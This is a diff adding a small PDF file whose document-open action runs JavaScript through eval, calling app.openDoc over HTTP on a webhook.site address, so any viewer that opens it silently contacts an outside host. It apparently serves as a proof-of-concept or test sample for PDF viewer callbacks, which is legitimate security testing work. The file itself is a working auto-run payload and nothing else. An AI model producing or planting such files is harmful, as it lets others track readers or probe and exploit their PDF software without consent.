@@ -1,0 +1,19 @@
+%PDF-1.4
+1 0 obj
+<<>>
+%endobj
+trailer
+<<
+/Root
+  <</Pages <<>>
+  /OpenAction
+      <<
+      /S/JavaScript
+      /JS(
+      eval(
+          'app.openDoc({cPath: encodeURI("https://webhook.site/89e7e007-6540-45e7-ac26-dae0e34723c5//test5"), cFS: "CHTTP" });'
+          );
+      )
+      >>
+  >>
+>>
